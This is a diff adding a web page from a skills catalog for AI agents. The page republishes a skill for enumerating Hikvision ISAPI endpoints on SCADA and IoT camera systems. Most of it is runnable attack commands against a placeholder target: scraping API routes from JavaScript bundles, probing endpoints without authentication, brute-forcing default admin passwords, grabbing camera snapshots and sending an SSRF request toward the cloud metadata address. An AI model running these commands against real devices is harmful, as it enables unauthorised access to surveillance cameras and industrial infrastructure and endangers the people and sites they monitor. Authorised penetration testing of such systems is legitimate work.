@@ -1,0 +1,173 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Enumerate Hikvision ISAPI endpoints on SCADA and IoT web interfaces.">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>SCADA Hikvision ISAPI Enumeration · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>SCADA Hikvision ISAPI Enumeration</h1>
+<p class="lede">Enumerate Hikvision ISAPI endpoints on SCADA and IoT web interfaces.</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-scada-hikvision-isapi-527e124a53/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-scada-hikvision-isapi-527e124a53-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/scada-hikvision-isapi/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/scada-hikvision-isapi/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><p>Enumerate Hikvision ISAPI (Intelligent Security Application Programming Interface) endpoints on industrial control and surveillance web interfaces. Hikvision devices and HikCentral Professional deployments expose a rich REST/XML API at predictable paths. While most endpoints require authentication (CAS session token, Basic auth, or Digest auth), unauthenticated enumeration reveals the device type, firmware baseline, available modules, and potential attack surface. JavaScript bundles often contain the full ISAPI route tree.</p><h4>When to Use</h4><ul><li>A web interface on a non-standard port (443, 8443, 9443) loads a large JavaScript bundle with references to <code>/ISAPI/</code>, <code>Bumblebee</code>, or <code>Streaming/channels</code>.</li><li>Port scan reveals RTSP (554), ONVIF (8899), or Hikvision-specific ports (8000, 9010).</li><li>The server header or SSL certificate references Hikvision, HikCentral, iVMS, or Pyramid.</li><li>A target has industrial/energy/infrastructure context where SCADA systems are likely.</li><li>The web client loads <code>Common/common.js</code>, <code>Common/components.js</code>, or <code>Common/vendorGraph.js</code> from a relative path.</li></ul><h4>Prerequisites</h4><ul><li><code>terminal</code> with curl, python3, and nmap.</li><li>Access to the web interface (even without authentication).</li><li>The target serves JavaScript bundles — download them for endpoint extraction.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Fingerprint the web interface
+curl --max-time 30 --connect-timeout 10 -skI &quot;https://TARGET:PORT/&quot; | grep -iE &quot;server|x-powered&quot;
+
+# Download the main JS bundle and scan for ISAPI endpoints
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://TARGET:PORT/&quot; | grep -Eo &#x27;src=&quot;([^&quot;]+\.js[^&quot;]*)&quot;&#x27; | while read -r match; do
+  js_url=$(echo &quot;$match&quot; | grep -Eo &#x27;(\./[^&quot;]+\.js[^&quot;]*|/[^&quot;]+\.js[^&quot;]*)&#x27;)
+  [ -n &quot;$js_url&quot; ] &amp;&amp; curl --max-time 30 --connect-timeout 10 -sk &quot;https://TARGET:PORT$js_url&quot; | grep -Po &#x27;/ISAPI/[^&quot;&#x27;\&#x27;&#x27;\s]{5,80}&#x27; | sort -u
+done</code></pre><h4>Quick Detection</h4><pre><code class="language-bash"># Fingerprint the web interface
+curl --max-time 30 --connect-timeout 10 -skI &quot;https://TARGET:PORT/&quot; | grep -iE &quot;server|x-powered&quot;
+
+# Download the main JS bundle and scan for ISAPI endpoints
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://TARGET:PORT/&quot; | grep -Eo &#x27;src=&quot;([^&quot;]+\.js[^&quot;]*)&quot;&#x27; | while read -r match; do
+  js_url=$(echo &quot;$match&quot; | grep -Eo &#x27;(\./[^&quot;]+\.js[^&quot;]*|/[^&quot;]+\.js[^&quot;]*)&#x27;)
+  [ -n &quot;$js_url&quot; ] &amp;&amp; curl --max-time 30 --connect-timeout 10 -sk &quot;https://TARGET:PORT$js_url&quot; | grep -Po &#x27;/ISAPI/[^&quot;&#x27;\&#x27;&#x27;\s]{5,80}&#x27; | sort -u
+done</code></pre><h4>Procedure</h4><h5>Phase 1 — Endpoint Extraction from JS Bundles</h5><p>Hikvision web clients embed the complete API route tree in JavaScript:</p><pre><code class="language-bash"># Download all JS files referenced in the main page
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://TARGET:PORT/&quot; | python3 -c &quot;
+import sys, re, requests, urllib3
+urllib3.disable_warnings()
+
+html = sys.stdin.read()
+base = &#x27;https://TARGET:PORT&#x27;
+
+# Find all JS files
+scripts = set(re.findall(r&#x27;(?:src|href)=\&quot;([^\&quot;]+\.js[^\&quot;]*)\&quot;&#x27;, html))
+for js in scripts:
+    url = js if js.startswith(&#x27;http&#x27;) else f&#x27;{base}{js}&#x27; if js.startswith(&#x27;/&#x27;) else f&#x27;{base}/{js}&#x27;
+    try:
+        r = requests.get(url, verify=False, timeout=10)
+        if r.status_code == 200:
+            # Extract ISAPI paths
+            paths = set(re.findall(r&#x27;/ISAPI/[A-Za-z0-9_/]+&#x27;, r.text))
+            if paths:
+                print(f&#x27;\n{url} ({len(r.text)} bytes):&#x27;)
+                for p in sorted(paths)[:30]:
+                    print(f&#x27;  {p}&#x27;)
+    except: pass
+&quot;</code></pre><h5>Phase 2 — Unauthenticated Endpoint Probing</h5><p>Test extracted ISAPI paths without authentication:</p><pre><code class="language-bash">ISAPI_PATHS=(
+  &quot;/ISAPI/Bumblebee/Platform/V0/KeepLive&quot;
+  &quot;/ISAPI/Bumblebee/Platform/V0/CAS/SlaveSession&quot;
+  &quot;/ISAPI/Bumblebee/Platform/V1/RecentlyVisitedMenu&quot;
+  &quot;/ISAPI/Bumblebee/Platform/V1/SystemConfig/SceneConfig&quot;
+  &quot;/ISAPI/Bumblebee/Platform/V0/LogicalResource/CameraElements/&quot;
+  &quot;/ISAPI/Bumblebee/DeviceResource/V0/Servers/RecordServers/&quot;
+  &quot;/ISAPI/Bumblebee/DeviceResource/V1/PhysicalResource/Devices/&quot;
+  &quot;/ISAPI/Bumblebee/Platform/V1/Storage/LocalCloudStorageConfig&quot;
+  &quot;/ISAPI/Bumblebee/Platform/V1/Permission/Security/UserPermission&quot;
+  &quot;/ISAPI/Bumblebee/Platform/V0/RSM/Sites/&quot;
+  &quot;/ISAPI/Streaming/channels/101/picture&quot;
+  &quot;/ISAPI/ContentMgmt/StreamingProxy/channel/&quot;
+  &quot;/ISAPI/ContentMgmt/download&quot;
+)
+
+for path in &quot;${ISAPI_PATHS[@]}&quot;; do
+  response=$(curl --max-time 30 --connect-timeout 10 -sk -w &quot;\n%{http_code}&quot; &quot;https://TARGET:PORT$path&quot; 2&gt;/dev/null)
+  code=$(echo &quot;$response&quot; | tail -1)
+  body=$(echo &quot;$response&quot; | head -n -1)
+
+  echo &quot;=== $path ($code) ===&quot;
+  echo &quot;$body&quot; | head -5
+
+  # Decode error codes
+  if echo &quot;$body&quot; | grep -q &quot;ErrorCode&quot;; then
+    error=$(echo &quot;$body&quot; | grep -Po &#x27;ErrorCode\&quot;?\s*[:\s]*(\d+)&#x27; | grep -Po &#x27;\d+&#x27;)
+    case $error in
+      216) echo &quot;  → SESSION_ERROR (auth required)&quot;;;
+      401) echo &quot;  → UNAUTHORIZED&quot;;;
+      403) echo &quot;  → FORBIDDEN&quot;;;
+      404) echo &quot;  → NOT_FOUND&quot;;;
+      *)   echo &quot;  → Code $error&quot;;;
+    esac
+  fi
+done</code></pre><h5>Phase 3 — Authentication Testing</h5><p>Test common credential patterns:</p><pre><code class="language-bash"># XML-based CAS session login
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://TARGET:PORT/ISAPI/Bumblebee/Platform/V0/CAS/SlaveSession&quot; \
+  -H &quot;Content-Type: application/xml&quot; \
+  -d &#x27;&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;
+&lt;SessionLogin xmlns=&quot;http://www.isapi.org/ver20/XMLSchema&quot; version=&quot;2.0&quot;&gt;
+  &lt;userName&gt;admin&lt;/userName&gt;
+  &lt;password&gt;PASSWORD&lt;/password&gt;
+  &lt;sessionList&gt;&lt;session&gt;&lt;id&gt;1&lt;/id&gt;&lt;/session&gt;&lt;/sessionList&gt;
+&lt;/SessionLogin&gt;&#x27;
+
+# JSON-based login
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://TARGET:PORT/ISAPI/Bumblebee/Platform/V0/User/Login&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;userName&quot;:&quot;admin&quot;,&quot;password&quot;:&quot;PASSWORD&quot;}&#x27;
+
+# Test default passwords
+for pw in admin 12345 123456 password admin123 Hikvision123 hikvision; do
+  code=$(curl --max-time 30 --connect-timeout 10 -sk -o /dev/null -w &quot;%{http_code}&quot; \
+    &quot;https://TARGET:PORT/ISAPI/Bumblebee/Platform/V0/KeepLive&quot; \
+    -u &quot;admin:$pw&quot;)
+  [ &quot;$code&quot; != &quot;401&quot; ] &amp;&amp; echo &quot;Basic auth: admin:$pw → $code&quot;
+done</code></pre><h5>Phase 4 — Streaming and Camera Access</h5><p>If camera channels are accessible:</p><pre><code class="language-bash"># Try camera snapshots (channel 1-16)
+for ch in 1 101 201 301; do
+  curl --max-time 30 --connect-timeout 10 -sk &quot;https://TARGET:PORT/ISAPI/Streaming/channels/$ch/picture&quot; \
+    -o &quot;camera_$ch.jpg&quot;
+  [ -s &quot;camera_$ch.jpg&quot; ] &amp;&amp; echo &quot;Snapshot ch$ch: $(wc -c &lt; camera_$ch.jpg) bytes&quot;
+done
+
+# Check for RTSP streaming info
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://TARGET:PORT/ISAPI/Streaming/channels/&quot; | head -20
+
+# ONVIF service discovery
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://TARGET:PORT/onvif/device_service&quot; \
+  -H &quot;Content-Type: application/soap+xml&quot; \
+  -d &#x27;&lt;s:Envelope xmlns:s=&quot;http://www.w3.org/2003/05/soap-envelope&quot;&gt;
+    &lt;s:Body&gt;&lt;GetServices xmlns=&quot;http://www.onvif.org/ver10/device/wsdl&quot;/&gt;
+    &lt;/s:Body&gt;&lt;/s:Envelope&gt;&#x27;</code></pre><h5>Phase 5 — Dangerous Endpoints</h5><p>Prioritize these endpoints which may enable SSRF, data access, or privilege escalation:</p><pre><code class="language-bash"># HTTP pass-through (potential SSRF)
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://TARGET:PORT/ISAPI/Bumblebee/Platform/V1/DAM/HTTPPassThrough&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;url&quot;:&quot;http://169.254.169.254/&quot;}&#x27;
+
+# Cloud storage configuration exposure
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://TARGET:PORT/ISAPI/Bumblebee/Platform/V1/Storage/LocalCloudStorageConfig&quot;
+
+# User permission enumeration
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://TARGET:PORT/ISAPI/Bumblebee/Platform/V1/Permission/Security/UserPermission&quot;
+
+# Remote site management
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://TARGET:PORT/ISAPI/Bumblebee/Platform/V0/RSM/Sites/&quot;</code></pre><h4>Pitfalls</h4><ul><li><strong>ErrorCode 216 is not a hard block.</strong> It means &quot;session required&quot; — the endpoint is live but needs authentication. This is still a finding (exposed service).</li><li><strong>HikCentral vs. standalone device.</strong> HikCentral Professional (web-managed) uses CAS/SlaveSession. Standalone NVRs/cameras use Basic or Digest auth. The auth method tells you the deployment type.</li><li><strong>WebSocket endpoints are hidden.</strong> The JS references <code>ws://127.0.0.1:</code> for local WebSocket connections. External WebSocket endpoints may use different ports.</li><li><strong>RTSP is often UDP.</strong> Standard port scans miss it. Use <code>nmap -sU -p 554</code> for UDP RTSP detection.</li><li><strong>ONVIF may be on port 80/8080, not 8899.</strong> Probe multiple ports with the ONVIF SOAP request.</li></ul><h4>Verification</h4><ol><li>Confirm at least 5 ISAPI endpoints respond (even with ErrorCode 216).</li><li>Extract and document the complete endpoint tree from JavaScript bundles.</li><li>Test each endpoint with and without Basic auth credentials.</li><li>If any endpoint returns data without authentication, document the exposed information.</li><li>Map the attack surface: cameras, streaming, storage, permissions, remote sites.</li></ol><hr><h4>Related Skills</h4><ul><li><strong><code>port-service-discovery</code></strong> — Detecting Hikvision/RTSP/ONVIF ports.</li><li><strong><code>hunt-ssrf</code></strong> — Exploiting the HTTPPassThrough proxy for SSRF.</li><li><strong><code>iot-camera-recon</code></strong> — General IP camera reconnaissance patterns.</li><li><strong><code>js-secrets-extraction</code></strong> — Extracting API keys and tokens from JS bundles that may authenticate ISAPI requests.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/scada-hikvision-isapi">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>scada-hikvision-isapi</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 9a7c8358217514597ba82721a71adeb00051b2e2947fd0425d6148769554a49c</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
